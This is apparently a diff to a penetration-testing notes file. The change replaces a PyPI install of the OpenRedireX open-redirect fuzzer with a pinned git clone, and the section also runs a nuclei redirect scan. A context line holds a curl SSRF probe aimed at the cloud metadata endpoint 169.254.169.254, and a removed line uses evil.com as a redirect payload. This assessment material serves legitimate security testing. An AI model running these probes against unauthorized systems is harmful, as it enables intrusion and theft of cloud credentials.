@@ -143,8 +143,10 @@ curl -s "https://$TARGET/fetch?url=http://169.254.169.254/latest/meta-data/" \
 ## Automation
 ```bash
 # openredirex
-pip3 install openredirex
-openredirex -l recon/$TARGET/redirect-candidates.txt -p evil.com
+# Install from source at a pinned commit; the PyPI `openredirex` name is held by a third party.
+# URLs are read from stdin; FUZZ in each URL is replaced by every payload in the -p file.
+git clone https://github.com/devanshbatham/OpenRedireX && git -C OpenRedireX checkout 383aea012eed8f3dce2b285d6df73fe5512fde03
+cat recon/$TARGET/redirect-candidates.txt | python3 OpenRedireX/openredirex.py -p OpenRedireX/payloads.txt -c 10
 
 # nuclei
 nuclei -u https://$TARGET -t redirect/ -severity medium,high
